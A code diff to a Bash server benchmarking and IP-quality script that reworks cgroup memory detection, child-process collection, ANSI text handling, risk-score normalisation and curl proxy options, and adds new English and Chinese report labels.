@@ -4,13 +4,13 @@
 # ==============================================================================
 # Server DeepProbe (sdp.sh) — Comprehensive Server Deep Inspection & Benchmark
 # Modules:
-#   1. Hardware, Bare-Metal SMART Telemetry, Memory, FIO & Geekbench 5
+#   1. Hardware, Bare-Metal SMART Telemetry, Memory, FIO, CPU DeepProbe & GB5
 #   2. Dual-Stack IP Quality, RIR/BGP, Multi-DB Risk, Streaming/AI & Mail/DNSBL
 #   3. Global/China Latency, NextTrace 9-Route Backtrace & 10Gbps+ Speedtest
 # ==============================================================================
 
 SCRIPT_NAME="Server DeepProbe"
-CORE_VERSION="v2026.12.27"
+CORE_VERSION="v2026.12.28"
 PROJECT_URL="https://github.com/Stance-git/server-deep-probe"
 
 if ((BASH_VERSINFO[0] < 4)); then
@@ -45,6 +45,7 @@ _OUTPUT_CREATED=0
 MODE_NO_DEP=0
 MODE_YES_DEP=0
 SKIP_MAIL=0
+SKIP_CPUBENCH=0
 SKIP_GB5=0
 SKIP_FIO=0
 SKIP_MEMBENCH=0
@@ -102,9 +103,7 @@ EPHEMERAL_SWAP_FILE=""
 ACTIVE_TEMP_FILES=()
 KEEP_INSTALLED_DEPS=0
 SDP_PKG_MGR=""
-SDP_PRE_PKGS=""
 SDP_TEMP_PKGS=()
-APT_LISTS_WAS_EMPTY=0
 
 # Module Artifacts & Accumulators
 HW_IMG_URL=""
@@ -131,84 +130,148 @@ SUMMARY_PILLS_PLAIN=""
 
 declare -A L
 
-# Read live memory & swap headroom in KiB (clamped to cgroup v1/v2 container limits & compatible with old kernels)
-# Output: mem_tot_kb|mem_avail_kb|swap_tot_kb|swap_free_kb
+# Read live memory & swap headroom in KiB (clamped to every ancestor cgroup v1/v2 layer & compatible with old kernels)
+# Output: mem_tot_kb|mem_avail_kb|swap_tot_kb|swap_free_kb  (mem_avail_kb = -1 only when no source yielded a reading; 0 when exhausted)
 read_live_mem_kb() {
+    local proc_mem="${SDP_PROC_MEMINFO:-/proc/meminfo}"
+    local proc_cg="${SDP_PROC_CGROUP:-/proc/self/cgroup}"
+    local cg_root="${SDP_CGROUP_ROOT:-/sys/fs/cgroup}"
+    cg_root="${cg_root%/}"
+    [[ -z "$cg_root" ]] && cg_root="/sys/fs/cgroup"
+
     local mt=0 ma=0 mf=0 mb=0 mc=0 msr=0 st=0 sf=0 k v _
-    if [[ -r /proc/meminfo ]]; then
+    local have_mem=0 has_ma_field=0 have_sw=0
+    if [[ -r "$proc_mem" ]]; then
         while read -r k v _; do
             case "$k" in
                 MemTotal:)     mt=$v ;;
-                MemAvailable:) ma=$v ;;
+                MemAvailable:) ma=$v; has_ma_field=1 ;;
                 MemFree:)      mf=$v ;;
                 Buffers:)      mb=$v ;;
                 Cached:)       mc=$v ;;
                 SReclaimable:) msr=$v ;;
                 SwapTotal:)    st=$v ;;
-                SwapFree:)     sf=$v ;;
+                SwapFree:)     sf=$v; have_sw=1 ;;
             esac
-        done </proc/meminfo
+        done <"$proc_mem"
     fi
-    if ((ma <= 0 && mt > 0)); then
+    if ((has_ma_field == 0 && mt > 0)); then
         ma=$((mf + mb + mc + msr))
         ((ma > mt)) && ma=$mt
     fi
-
-    # Clamp against cgroup v2 / v1 container memory limits (prevents /proc/meminfo host-RAM illusion in LXC/Docker)
-    local cg2_dir="" cg_sub=""
-    if [[ -r /proc/self/cgroup ]]; then
-        cg_sub=$(awk -F: '$1 == "0" {print $3; exit}' /proc/self/cgroup 2>/dev/null || true)
-    fi
-    if [[ -n "$cg_sub" && -r "/sys/fs/cgroup${cg_sub%/}/memory.max" ]]; then
-        cg2_dir="/sys/fs/cgroup${cg_sub%/}"
-    elif [[ -r /sys/fs/cgroup/memory.max ]]; then
-        cg2_dir="/sys/fs/cgroup"
+    if ((mt > 0 || has_ma_field == 1)); then
+        ((ma < 0)) && ma=0
+        have_mem=1
     fi
 
-    if [[ -n "$cg2_dir" ]]; then
-        local cmax="" ccur=0 cfile=0 swmax=""
-        cmax=$(cat "$cg2_dir/memory.max" 2>/dev/null || true)
-        if [[ "$cmax" =~ ^[0-9]+$ ]] && ((cmax > 0 && (mt == 0 || cmax / 1024 < mt))); then
-            local cg_lim_kb=$((cmax / 1024))
-            [[ -r "$cg2_dir/memory.current" ]] && ccur=$(cat "$cg2_dir/memory.current" 2>/dev/null || echo 0)
-            [[ -r "$cg2_dir/memory.stat" ]] && cfile=$(awk '$1 == "file" {print $2; exit}' "$cg2_dir/memory.stat" 2>/dev/null || echo 0)
-            [[ "$ccur" =~ ^[0-9]+$ ]] || ccur=0
-            [[ "$cfile" =~ ^[0-9]+$ ]] || cfile=0
-            local cg_anon_kb=$(((ccur > cfile ? ccur - cfile : 0) / 1024))
-            local cg_av_kb=$((cg_lim_kb > cg_anon_kb ? cg_lim_kb - cg_anon_kb : 0))
-            mt=$cg_lim_kb
-            ((cg_av_kb < ma || ma == 0)) && ma=$cg_av_kb
-        fi
-        if [[ -r "$cg2_dir/memory.swap.max" ]]; then
-            swmax=$(cat "$cg2_dir/memory.swap.max" 2>/dev/null || true)
-            if [[ "$swmax" == "0" ]]; then
-                st=0; sf=0
-            elif [[ "$swmax" =~ ^[0-9]+$ ]] && ((swmax / 1024 < sf)); then
-                local sw_lim_kb=$((swmax / 1024))
-                local sw_cur_b=0
-                [[ -r "$cg2_dir/memory.swap.current" ]] && sw_cur_b=$(cat "$cg2_dir/memory.swap.current" 2>/dev/null || echo 0)
-                [[ "$sw_cur_b" =~ ^[0-9]+$ ]] || sw_cur_b=0
-                st=$sw_lim_kb
-                sf=$((sw_lim_kb > sw_cur_b / 1024 ? sw_lim_kb - sw_cur_b / 1024 : 0))
+    # Clamp against every ancestor cgroup v2 / v1 layer's own remaining headroom (prevents parent-slice exhaustion blind spots)
+    local cg2_leaf="" cg_sub="" cg1_sub=""
+    if [[ -r "$proc_cg" ]]; then
+        cg_sub=$(awk -F: '$1 == "0" {print $3; exit}' "$proc_cg" 2>/dev/null || true)
+        cg1_sub=$(awk -F: '("," $2 ",") ~ /,memory,/ {print $3; exit}' "$proc_cg" 2>/dev/null || true)
+    fi
+    if [[ -n "$cg_sub" && -d "${cg_root}${cg_sub%/}" ]]; then
+        cg2_leaf="${cg_root}${cg_sub%/}"
+    elif [[ -r "${cg_root}/memory.max" || -r "${cg_root}/cgroup.controllers" ]]; then
+        cg2_leaf="$cg_root"
+    fi
+
+    if [[ -n "$cg2_leaf" ]]; then
+        local walk="$cg2_leaf" sw_zero=0
+        while [[ "$walk" == "$cg_root" || "$walk" == "${cg_root}/"* ]]; do
+            if [[ -r "$walk/memory.max" ]]; then
+                local v_max
+                v_max=$(cat "$walk/memory.max" 2>/dev/null || true)
+                if [[ "$v_max" =~ ^[0-9]+$ ]] && ((v_max > 0)); then
+                    local cg_lim_kb=$((v_max / 1024))
+                    local ccur=0 cfile=0 cshm=0
+                    [[ -r "$walk/memory.current" ]] && ccur=$(cat "$walk/memory.current" 2>/dev/null || echo 0)
+                    if [[ -r "$walk/memory.stat" ]]; then
+                        read -r cfile cshm < <(awk '$1=="file"{f=$2} $1=="shmem"{s=$2} END{printf "%s %s\n", f+0, s+0}' "$walk/memory.stat" 2>/dev/null || echo "0 0")
+                    fi
+                    [[ "$ccur" =~ ^[0-9]+$ ]] || ccur=0
+                    [[ "$cfile" =~ ^[0-9]+$ ]] || cfile=0
+                    [[ "$cshm" =~ ^[0-9]+$ ]] || cshm=0
+                    # Exclude unevictable shmem/tmpfs from reclaimable page-cache estimate at this exact cgroup layer
+                    local evict_b=$((cfile > cshm ? cfile - cshm : 0))
+                    local cg_used_b=$((ccur > evict_b ? ccur - evict_b : 0))
+                    local cg_av_kb=$((v_max > cg_used_b ? (v_max - cg_used_b) / 1024 : 0))
+                    ((mt == 0 || cg_lim_kb < mt)) && mt=$cg_lim_kb
+                    if ((have_mem == 0 || cg_av_kb < ma)); then
+                        ma=$cg_av_kb
+                    fi
+                    have_mem=1
+                fi
             fi
+            if [[ -r "$walk/memory.swap.max" ]]; then
+                local v_sw
+                v_sw=$(cat "$walk/memory.swap.max" 2>/dev/null || true)
+                if [[ "$v_sw" == "0" ]]; then
+                    sw_zero=1
+                elif [[ "$v_sw" =~ ^[0-9]+$ ]]; then
+                    local sw_lim_kb=$((v_sw / 1024))
+                    local sw_cur_b=0
+                    [[ -r "$walk/memory.swap.current" ]] && sw_cur_b=$(cat "$walk/memory.swap.current" 2>/dev/null || echo 0)
+                    [[ "$sw_cur_b" =~ ^[0-9]+$ ]] || sw_cur_b=0
+                    local sw_rem_kb=$((v_sw > sw_cur_b ? (v_sw - sw_cur_b) / 1024 : 0))
+                    ((st == 0 || sw_lim_kb < st)) && st=$sw_lim_kb
+                    if ((have_sw == 0 || sw_rem_kb < sf)); then
+                        sf=$sw_rem_kb
+                    fi
+                    have_sw=1
+                fi
+            fi
+            [[ "$walk" == "$cg_root" ]] && break
+            walk="${walk%/*}"
+            [[ -z "$walk" ]] && break
+        done
+        if ((sw_zero == 1)); then
+            st=0; sf=0
         fi
-    elif [[ -r /sys/fs/cgroup/memory/memory.limit_in_bytes ]]; then
-        local c1max="" c1cur=0 c1cache=0
-        c1max=$(cat /sys/fs/cgroup/memory/memory.limit_in_bytes 2>/dev/null || true)
-        if [[ "$c1max" =~ ^[0-9]+$ ]] && ((c1max > 0 && c1max < 9000000000000000 && (mt == 0 || c1max / 1024 < mt))); then
-            local cg1_lim_kb=$((c1max / 1024))
-            [[ -r /sys/fs/cgroup/memory/memory.usage_in_bytes ]] && c1cur=$(cat /sys/fs/cgroup/memory/memory.usage_in_bytes 2>/dev/null || echo 0)
-            [[ -r /sys/fs/cgroup/memory/memory.stat ]] && c1cache=$(awk '$1 == "cache" {print $2; exit}' /sys/fs/cgroup/memory/memory.stat 2>/dev/null || echo 0)
-            [[ "$c1cur" =~ ^[0-9]+$ ]] || c1cur=0
-            [[ "$c1cache" =~ ^[0-9]+$ ]] || c1cache=0
-            local cg1_anon_kb=$(((c1cur > c1cache ? c1cur - c1cache : 0) / 1024))
-            local cg1_av_kb=$((cg1_lim_kb > cg1_anon_kb ? cg1_lim_kb - cg1_anon_kb : 0))
-            mt=$cg1_lim_kb
-            ((cg1_av_kb < ma || ma == 0)) && ma=$cg1_av_kb
-        fi
+    else
+        local cg1_root="${cg_root}/memory"
+        local cg1_dir="$cg1_root"
+        [[ -n "$cg1_sub" && -d "${cg1_root}${cg1_sub%/}" ]] && cg1_dir="${cg1_root}${cg1_sub%/}"
+        local walk1="$cg1_dir"
+        while [[ "$walk1" == "$cg1_root" || "$walk1" == "${cg1_root}/"* ]]; do
+            if [[ -r "$walk1/memory.limit_in_bytes" ]]; then
+                local c1max="" c1hier="" c1cur=0 c1cache=0 c1shm=0
+                c1max=$(cat "$walk1/memory.limit_in_bytes" 2>/dev/null || true)
+                if [[ -r "$walk1/memory.stat" ]]; then
+                    read -r c1cache c1shm c1hier < <(awk '
+                        $1=="total_cache" || ($1=="cache" && !c){c=$2}
+                        $1=="total_shmem" || ($1=="shmem" && !s){s=$2}
+                        $1=="hierarchical_memory_limit"{h=$2}
+                        END{printf "%s %s %s\n", c+0, s+0, h}
+                    ' "$walk1/memory.stat" 2>/dev/null || echo "0 0 ")
+                fi
+                if [[ "$c1hier" =~ ^[0-9]+$ ]] && ((c1hier > 0)) && { ! [[ "$c1max" =~ ^[0-9]+$ ]] || ((c1hier < c1max)); }; then
+                    c1max="$c1hier"
+                fi
+                if [[ "$c1max" =~ ^[0-9]+$ ]] && ((c1max > 0 && c1max < 9000000000000000)); then
+                    local cg1_lim_kb=$((c1max / 1024))
+                    [[ -r "$walk1/memory.usage_in_bytes" ]] && c1cur=$(cat "$walk1/memory.usage_in_bytes" 2>/dev/null || echo 0)
+                    [[ "$c1cur" =~ ^[0-9]+$ ]] || c1cur=0
+                    [[ "$c1cache" =~ ^[0-9]+$ ]] || c1cache=0
+                    [[ "$c1shm" =~ ^[0-9]+$ ]] || c1shm=0
+                    local ev1_b=$((c1cache > c1shm ? c1cache - c1shm : 0))
+                    local cg1_used_b=$((c1cur > ev1_b ? c1cur - ev1_b : 0))
+                    local cg1_av_kb=$((c1max > cg1_used_b ? (c1max - cg1_used_b) / 1024 : 0))
+                    ((mt == 0 || cg1_lim_kb < mt)) && mt=$cg1_lim_kb
+                    if ((have_mem == 0 || cg1_av_kb < ma)); then
+                        ma=$cg1_av_kb
+                    fi
+                    have_mem=1
+                fi
+            fi
+            [[ "$walk1" == "$cg1_root" ]] && break
+            walk1="${walk1%/*}"
+            [[ -z "$walk1" ]] && break
+        done
     fi
 
-    printf '%s|%s|%s|%s\n' "${mt:-0}" "${ma:-0}" "${st:-0}" "${sf:-0}"
+    ((have_mem == 0)) && ma=-1
+    printf '%s|%s|%s|%s\n' "${mt:-0}" "$ma" "${st:-0}" "${sf:-0}"
 }
 
 # Pure-Bash descendant PID collector via /proc/<pid>/stat (zero dependency on ps/pgrep)
@@ -241,7 +304,22 @@ _collect_descendant_pids() {
         done
         ((${#desc_list[@]} > 0)) && printf '%s\n' "${desc_list[@]}"
     elif command -v ps >/dev/null 2>&1; then
-        ps -eo pid=,ppid= 2>/dev/null | awk -v r="$root_pid" -v s="$cur_self" '$2 == r && $1 != s {print $1}'
+        ps -eo pid=,ppid= 2>/dev/null | awk -v r="$root_pid" -v s="$cur_self" '
+            { p = $1 + 0; pp = $2 + 0; if (p > 0 && p != s) kids[pp] = kids[pp] " " p }
+            END {
+                q[1] = r + 0; qh = 1; qt = 1
+                while (qh <= qt) {
+                    cur = q[qh++]
+                    n = split(kids[cur], arr, " ")
+                    for (i = 1; i <= n; i++) {
+                        c = arr[i] + 0
+                        if (c > 0 && c != (r + 0) && c != (s + 0) && !seen[c]++) {
+                            print c
+                            q[++qt] = c
+                        }
+                    }
+                }
+            }'
     fi
 }
 
@@ -471,6 +549,7 @@ init_lang() {
         L[prog_hw_sys]="Collecting hardware & SMART telemetry ..."
         L[prog_hw_mem]="Running DRAM throughput & latency benchmark ..."
         L[prog_hw_fio]="Running FIO disk I/O benchmark ..."
+        L[prog_hw_cpu]="Running multi-core CPU & topology deep benchmark ..."
         L[prog_hw_gb5]="Running Geekbench 5 CPU benchmark ..."
         L[prog_db]="Querying IP quality databases ..."
         L[prog_media]="Checking global streaming & AI services ..."
@@ -499,6 +578,7 @@ init_lang() {
         L[s1_title]="1. Basic Information"
         L[s1_asn]="ASN:                "
         L[s1_noasn]="Not Assigned"
+        L[s1_unkasn]="Unknown"
         L[s1_org]="Organization:       "
         L[s1_l2]="Prefix Assignment:  "
         L[s1_hist]="Prefix History:     "
@@ -516,10 +596,13 @@ init_lang() {
         L[s1_attr]="IP Attributes:      "
         L[s1_native]=" Native IP "
         L[s1_bcast]=" Broadcast "
+        L[s1_unver]=" Unverified "
         L[s1_dual_isp]=" Dual-ISP Residential "
         L[s1_isp]=" Residential ISP "
         L[s1_single_host]=" Single-ISP Hosting "
+        L[s1_ent]=" Enterprise / Edu "
         L[s1_hosting]=" Datacenter / Cloud "
+        L[s1_own_unk]=" Unknown Type "
 
         L[s2_title]="2. IP Type Attributes"
         L[s2_db]="Database:  "
@@ -562,9 +645,12 @@ init_lang() {
         L[s6_title]="6. Email Connectivity & Reputation Check"
         L[s6_p25]="Port 25 Outbound:   "
         L[s6_p25_ok]="${Font_Green}Available (ESMTP Handshake OK)${Font_Suffix}"
+        L[s6_p25_banner]="${Font_Yellow}Port Open (220 Banner Only, EHLO Incomplete)${Font_Suffix}"
         L[s6_p25_no]="${Font_Red}Blocked (Outbound Timeout/Refused)${Font_Suffix}"
         L[s6_p25_rej]="${Font_Yellow}Port Open, Policy/RBL Rejected (421/554)${Font_Suffix}"
         L[s6_p25_px_no]="${Font_Red}Blocked (Proxy or Remote Node Restricts Port 25)${Font_Suffix}"
+        L[s6_p25_no6]="${Font_D}Untested (Remote MX Lack IPv6 AAAA)${Font_Suffix}"
+        L[s6_p25_dnserr]="${Font_Yellow}Untested (MX DNS Lookup Failed)${Font_Suffix}"
         L[s6_p25_listen]=" ${Font_D}[Local :25 listened; tested via ephemeral port]${Font_Suffix}"
         L[s6_rdns]="Mail rDNS/FCrDNS:   "
         L[s6_conn]="Direct MX Delivery: "
@@ -575,6 +661,7 @@ init_lang() {
         L[s6_bl_clean]="${Font_Green}Clean ${Font_B}"
         L[s6_bl_mark]="${Font_Yellow}Policy/Mark ${Font_B}"
         L[s6_bl_hit]="${Font_Red}Listed ${Font_B}"
+        L[s6_bl_err]="${Font_Yellow}DNS Query Timeout / Unavailable${Font_Suffix}"
         L[s6_bl_hits_lbl]="Listed RBLs:        "
     else
         L[err_param]="错误：参数无效或存在冲突！"
@@ -590,6 +677,7 @@ init_lang() {
         L[prog_hw_sys]="正在采集硬件与 SMART 信息 ..."
         L[prog_hw_mem]="正在测试内存吞吐与延迟 ..."
         L[prog_hw_fio]="正在执行 FIO 磁盘 I/O 测试 ..."
+        L[prog_hw_cpu]="正在执行处理器多核深度与拓扑基准测试 ..."
         L[prog_hw_gb5]="正在执行 Geekbench 5 测试 ..."
         L[prog_db]="正在查询多源 IP 质量数据库 ..."
         L[prog_media]="正在检测跨国流媒体及 AI 服务 ..."
@@ -618,6 +706,7 @@ init_lang() {
         L[s1_title]="一、基础信息"
         L[s1_asn]="自治系统号：    "
         L[s1_noasn]="未分配"
+        L[s1_unkasn]="未知"
         L[s1_org]="组织：          "
         L[s1_l2]="网段归属：      "
         L[s1_hist]="网段历史：      "
@@ -635,10 +724,13 @@ init_lang() {
         L[s1_attr]="IP属性：        "
         L[s1_native]=" 原生IP "
         L[s1_bcast]=" 广播IP "
+        L[s1_unver]=" 归属待验 "
         L[s1_dual_isp]=" 双ISP家宽 "
         L[s1_isp]=" 家宽ISP "
         L[s1_single_host]=" 单ISP托管 "
+        L[s1_ent]=" 政企/教育网 "
         L[s1_hosting]=" 机房/云托管 "
+        L[s1_own_unk]=" 类型未知 "
 
         L[s2_title]="二、IP类型属性"
         L[s2_db]="数据库：   "
@@ -681,9 +773,12 @@ init_lang() {
         L[s6_title]="六、邮局连通性及邮件信誉检测"
         L[s6_p25]="25端口投递出站："
         L[s6_p25_ok]="${Font_Green}可用（ESMTP 握手正常）${Font_Suffix}"
+        L[s6_p25_banner]="${Font_Yellow}端口连通（仅收到 220 欢迎语，EHLO 未完成）${Font_Suffix}"
         L[s6_p25_no]="${Font_Red}阻断（出站连接超时/拒绝）${Font_Suffix}"
         L[s6_p25_rej]="${Font_Yellow}端口连通，但被远端邮局策略拒收 (421/554)${Font_Suffix}"
         L[s6_p25_px_no]="${Font_Red}不可达（代理或远端节点阻断 25 端口）${Font_Suffix}"
+        L[s6_p25_no6]="${Font_D}未测（测试邮局 MX 均无 IPv6 记录）${Font_Suffix}"
+        L[s6_p25_dnserr]="${Font_Yellow}待验（MX 域名解析失败）${Font_Suffix}"
         L[s6_p25_listen]=" ${Font_D}[本机已监听25端口，通过临时源端口实测出站]${Font_Suffix}"
         L[s6_rdns]="邮局rDNS校验：  "
         L[s6_conn]="主流邮局直投：  "
@@ -694,6 +789,7 @@ init_lang() {
         L[s6_bl_clean]="${Font_Green}正常 ${Font_B}"
         L[s6_bl_mark]="${Font_Yellow}策略标记 ${Font_B}"
         L[s6_bl_hit]="${Font_Red}黑名单 ${Font_B}"
+        L[s6_bl_err]="${Font_Yellow}DNS 查询超时或解析器不可用${Font_Suffix}"
         L[s6_bl_hits_lbl]="命中黑名单：    "
     fi
 }
@@ -736,6 +832,7 @@ Module & Mode Options:
   -E                   Shortcut for English output (-l en) / 英文报告输出
 
 Benchmark & Feature Toggles:
+  --skip-cpu           Skip multi-core CPU deep benchmark / 跳过处理器多核深度基准测试
   -G, --skip-gb        Skip Geekbench 5 CPU benchmark / 跳过 Geekbench 5 测试
   --skip-fio           Skip FIO disk I/O benchmark / 跳过 FIO 磁盘 I/O 测试
   --skip-mem           Skip DRAM throughput & latency benchmark / 跳过内存基准测试
@@ -780,7 +877,7 @@ type_badge() {
                 printf " ${Back_Green}${Font_White}${Font_B}  ISP   ${Font_Suffix} " ;;
             mobile|wireless|mob|cellular|mobile_carrier)
                 printf " ${Back_Green}${Font_White}${Font_B} Mobile ${Font_Suffix} " ;;
-            proxy|vpn*|tor*|residential_proxy|datacenter_proxy|public_proxy|web_proxy)
+            proxy*|*_proxy|vpn*|tor*)
                 printf " ${Back_Red}${Font_White}${Font_B} Proxy  ${Font_Suffix} " ;;
             hosting|dch|datacenter*|server|public_cloud|cloud)
                 printf " ${Back_Red}${Font_White}${Font_B}Hosting ${Font_Suffix} " ;;
@@ -811,7 +908,7 @@ type_badge() {
                 printf " ${Back_Green}${Font_White}${Font_B}  手机  ${Font_Suffix} " ;;
             residential_proxy)
                 printf " ${Back_Red}${Font_White}${Font_B}家宽代理${Font_Suffix} " ;;
-            proxy|vpn*|tor*|datacenter_proxy|public_proxy|web_proxy)
+            proxy*|*_proxy|vpn*|tor*)
                 printf " ${Back_Red}${Font_White}${Font_B}  代理  ${Font_Suffix} " ;;
             hosting|dch|datacenter*|server|public_cloud|cloud)
                 printf " ${Back_Red}${Font_White}${Font_B}  机房  ${Font_Suffix} " ;;
@@ -912,10 +1009,15 @@ clean_ansi() {
     printf '%s' "$1" | sed -E $'s/\x1b\\[[0-9;]*[a-zA-Z]//g; s/\\\\033\\[[0-9;]*m//g; s/^[[:space:]]+//; s/[[:space:]]+$//'
 }
 
+# Expand ONLY literal \033[ ANSI CSI prefixes without decoding backslashes in untrusted text
+_expand_ansi_esc() {
+    printf '%s' "${1//\\033\[/$'\033['}"
+}
+
 # Terminal display width (ASCII/Latin=1, combining=0, CJK/Fullwidth=2)
 display_width() {
     local expanded
-    expanded=$(printf '%b' "$1")
+    expanded=$(_expand_ansi_esc "$1")
     LC_ALL=C awk '
     BEGIN {
         for (i = 1; i < 256; i++) ord[sprintf("%c", i)] = i
@@ -986,49 +1088,56 @@ display_width() {
 
 # Pad or truncate UTF-8/ANSI text to exact display width (right-padded with spaces)
 pad_cols_right() {
-    local txt="$1" target_w="$2"
+    local txt
+    txt=$(_expand_ansi_esc "$1")
+    local target_w="$2"
     local cur_w
     cur_w=$(display_width "$txt")
     if ((cur_w < target_w)); then
-        printf "%b%*s" "$txt" "$((target_w - cur_w))" ""
+        printf "%s%*s" "$txt" "$((target_w - cur_w))" ""
     else
-        printf "%b" "$txt"
+        printf "%s" "$txt"
     fi
 }
 
 # Left-pad UTF-8/ANSI text to exact display width
 pad_cols_left() {
-    local txt="$1" target_w="$2"
+    local txt
+    txt=$(_expand_ansi_esc "$1")
+    local target_w="$2"
     local cur_w
     cur_w=$(display_width "$txt")
     if ((cur_w < target_w)); then
-        printf "%*s%b" "$((target_w - cur_w))" "" "$txt"
+        printf "%*s%s" "$((target_w - cur_w))" "" "$txt"
     else
-        printf "%b" "$txt"
+        printf "%s" "$txt"
     fi
 }
 
 # Center UTF-8/ANSI text inside exact display width
 center_cols() {
-    local txt="$1" target_w="$2"
+    local txt
+    txt=$(_expand_ansi_esc "$1")
+    local target_w="$2"
     local cur_w
     cur_w=$(display_width "$txt")
     if ((cur_w >= target_w)); then
-        printf "%b" "$txt"
+        printf "%s" "$txt"
         return
     fi
     local left=$(((target_w - cur_w) / 2))
     local right=$((target_w - cur_w - left))
-    printf "%*s%b%*s" "$left" "" "$txt" "$right" ""
+    printf "%*s%s%*s" "$left" "" "$txt" "$right" ""
 }
 
 center_line_72() {
-    local text="$1"
+    local text
+    text=$(_expand_ansi_esc "$1")
     local w
     w=$(display_width "$text")
     local pad=$(((72 - w) / 2))
     ((pad < 0)) && pad=0
-    printf "%*s%b\n" "$pad" "" "$text"
+    printf "%*s%s\n" "$pad" "" "$text"
 }
 
 wrap_text_cols() {
@@ -1280,9 +1389,49 @@ mask_fs_path() {
     printf '%s' "${out:-/}"
 }
 
+# Normalize numeric risk score in [0, 100] (strips octal-prone leading zeros; rejects <0, >100, non-numeric)
+norm_risk_score() {
+    local raw="${1:-}"
+    [[ "$raw" =~ ^[0-9]+(\.[0-9]+)?$ ]] || return 0
+    LC_ALL=C awk -v s="$raw" 'BEGIN {
+        v = s + 0
+        if (v < 0 || v > 100) exit
+        if (index(s, ".") > 0) {
+            out = sprintf("%.2f", v)
+            sub(/0+$/, "", out)
+            sub(/\.$/, "", out)
+            print out
+        } else {
+            printf "%d\n", int(v + 0.000001)
+        }
+    }'
+}
+
+invert_env_to_risk_score() {
+    local norm
+    norm=$(norm_risk_score "${1:-}")
+    [[ -n "$norm" ]] || return 0
+    LC_ALL=C awk -v s="$norm" 'BEGIN {
+        v = 100 - (s + 0)
+        if (v < 0) v = 0
+        if (v > 100) v = 100
+        if (index(s, ".") > 0) {
+            out = sprintf("%.2f", v)
+            sub(/0+$/, "", out)
+            sub(/\.$/, "", out)
+            print out
+        } else {
+            printf "%d\n", int(v + 0.5)
+        }
+    }'
+}
+
 # Risk score bar (Green -> Yellow -> Red; lower = better)
 render_score_bar() {
-    local label="$1" disp_txt="$2" val="$3" p3="$4" p4="$5" p5="$6" lbl_w="$7" risk_txt="$8"
+    local label="$1" disp_txt="$2" val_raw="$3" p3="$4" p4="$5" p5="$6" lbl_w="$7" risk_txt="$8"
+    local val_int="${val_raw%%.*}"
+    val_int=$((10#${val_int:-0}))
+    local val="$val_int"
     local lbl_pad=$((16 - lbl_w))
     ((lbl_pad < 1)) && lbl_pad=1
 
@@ -1760,6 +1909,7 @@ iso2_to_display_name() {
 setup_proxy() {
     local p="$1"
     RAW_PROXY="$p"
+    unset NO_PROXY no_proxy
     if [[ "$p" =~ ^socks5h://(.*)$ ]]; then
         PROXY_IS_SOCKS=1
         PROXY_LOCAL="socks5://${BASH_REMATCH[1]}"
@@ -1773,6 +1923,17 @@ setup_proxy() {
         PROXY_LOCAL="$p"
         PROXY_REMOTE="$p"
     fi
+}
+
+resolve_a() {
+    local host="$1" ip=""
+    if command -v dig >/dev/null 2>&1; then
+        ip=$(dig +short +time=2 +tries=1 A "$host" 2>/dev/null | grep -E '^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$' | head -n 1)
+    fi
+    if [[ -z "$ip" ]] && command -v getent >/dev/null 2>&1; then
+        ip=$(getent ahostsv4 "$host" 2>/dev/null | awk 'NR==1 && $1 ~ /^[0-9]+\.[0-9]+\.[0-9]+\.[0-9]+$/ {print $1; exit}')
+    fi
+    printf '%s' "$ip"
 }
 
 resolve_aaaa() {
@@ -1791,22 +1952,34 @@ resolve_aaaa() {
 }
 
 curl_q() {
-    if [[ -n "$USE_NIC" && -z "$RAW_PROXY" ]]; then
-        curl -q -A "$UA_CHROME" --noproxy '*' "$@"
-    else
-        curl -q -A "$UA_CHROME" "$@"
+    local -a q_args=()
+    if [[ -n "$RAW_PROXY" ]]; then
+        q_args+=(--noproxy '')
+        [[ -n "$USE_NIC" ]] && q_args+=(--interface "$USE_NIC")
+        # Add -x only if caller did not already pass -x / --proxy explicitly
+        local has_px=0 a
+        for a in "$@"; do
+            if [[ "$a" == "-x" || "$a" == "--proxy" || "$a" == --proxy=* ]]; then
+                has_px=1; break
+            fi
+        done
+        ((has_px == 0)) && q_args+=(-x "$PROXY_REMOTE")
+    elif [[ -n "$USE_NIC" ]]; then
+        q_args+=(--noproxy '*')
     fi
+    curl -q -A "$UA_CHROME" "${q_args[@]}" "$@"
 }
 
 curl_aux() {
-    local out=""
-    if [[ -n "$USE_NIC" && -z "$RAW_PROXY" ]]; then
-        out=$(curl -q -A "$UA_CHROME" --noproxy '*' --interface "$USE_NIC" "$@" 2>/dev/null || true)
+    local -a aux_args=()
+    if [[ -n "$RAW_PROXY" ]]; then
+        aux_args+=(--noproxy '')
+        [[ -n "$USE_NIC" ]] && aux_args+=(--interface "$USE_NIC")
+        aux_args+=(-x "$PROXY_REMOTE")
+    elif [[ -n "$USE_NIC" ]]; then
+        aux_args+=(--noproxy '*' --interface "$USE_NIC")
     fi
-    if [[ -z "$out" ]]; then
-        out=$(curl -q -A "$UA_CHROME" "$@" 2>/dev/null || true)
-    fi
-    printf '%s' "$out"
+    curl -q -A "$UA_CHROME" "${aux_args[@]}" "$@" 2>/dev/null || true
 }
 
 curl_s() {
@@ -1818,33 +1991,55 @@ curl_s() {
     [[ -n "$USE_NIC" ]] && args+=(--interface "$USE_NIC")
 
     if [[ -z "$RAW_PROXY" ]]; then
+        if [[ -n "$USE_NIC" ]]; then
+            if [[ "$stack" == "4" ]] && is_valid_ipv6 "$USE_NIC"; then return 6; fi
+            if [[ "$stack" == "6" ]] && is_valid_ipv4 "$USE_NIC"; then return 6; fi
+        fi
         args+=("-$stack")
         curl_q "${args[@]}" "$@" "$url"
         return $?
     fi
 
     if [[ $PROXY_IS_SOCKS -eq 1 ]]; then
+        local proto_stripped="${url#*://}"
+        local hostport="${proto_stripped%%/*}"
+        hostport="${hostport%%\?*}"
+        local host="$hostport"
+        local port="443"
+        [[ "$url" == http://* ]] && port="80"
+        if [[ "$hostport" =~ ^\[([^\]]+)\]:([0-9]+)$ ]]; then
+            host="${BASH_REMATCH[1]}"
+            port="${BASH_REMATCH[2]}"
+        elif [[ "$hostport" =~ ^\[([^\]]+)\]$ ]]; then
+            host="${BASH_REMATCH[1]}"
+        elif [[ "$hostport" == *:* ]]; then
+            host="${hostport%%:*}"
+            port="${hostport##*:}"
+        fi
+
         if [[ "$stack" == "4" ]]; then
+            if is_valid_ipv4 "$host"; then
+                args+=(-4 -x "$PROXY_LOCAL")
+                curl_q "${args[@]}" "$@" "$url"
+                return $?
+            fi
+            if [[ "$RAW_PROXY" == socks5h://* ]]; then
+                # Pin IPv4 via single-shot local A lookup when local DNS works; fall back to remote
+                # SOCKS5h DNS only when local A resolution is unavailable (never running curl twice).
+                local a4
+                a4=$(resolve_a "$host")
